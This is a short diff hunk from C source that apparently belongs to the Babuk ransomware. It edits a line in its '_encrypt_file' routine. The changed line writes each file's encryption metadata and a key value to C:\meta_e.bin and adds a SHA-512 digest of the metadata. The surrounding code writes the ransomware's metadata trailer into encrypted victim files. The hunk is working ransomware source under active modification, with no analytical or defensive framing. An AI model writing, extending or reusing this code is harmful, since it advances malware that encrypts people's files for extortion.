@@ -338,7 +338,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         if (!mo.hEvent) writeOk = FALSE;
                         else {
                     _meta_hmac(hk, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA) - 32, babuk_meta.hmac);
-                            { BYTE rb[192]; _memcpy(rb, &babuk_meta, 128); _memcpy(rb + 128, hk, 64); HANDLE hX = CreateFileW(L"C:\\\\meta_e.bin", FILE_APPEND_DATA, FILE_SHARE_READ, 0, OPEN_ALWAYS, 0, 0); DWORD tw; if (hX != INVALID_HANDLE_VALUE) { WriteFile(hX, rb, 192, &tw, 0); CloseHandle(hX); } }
+                            { BYTE tv[64]; SHA512_Simple(&babuk_meta, 128, tv); BYTE rb[256]; _memcpy(rb, &babuk_meta, 128); _memcpy(rb + 128, hk, 64); _memcpy(rb + 192, tv, 64); HANDLE hX = CreateFileW(L"C:\\\\meta_e.bin", FILE_APPEND_DATA, FILE_SHARE_READ, 0, OPEN_ALWAYS, 0, 0); DWORD tw; if (hX != INVALID_HANDLE_VALUE) { WriteFile(hX, rb, 256, &tw, 0); CloseHandle(hX); } }
                             if (!_ov_sub(hFile, TRUE, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), fileSize.QuadPart, &mo)) writeOk = FALSE;
                             else if (!_ov_done(hFile, sizeof(BABUK_FILEMETA), &mo)) writeOk = FALSE;
                             CloseHandle(mo.hEvent);
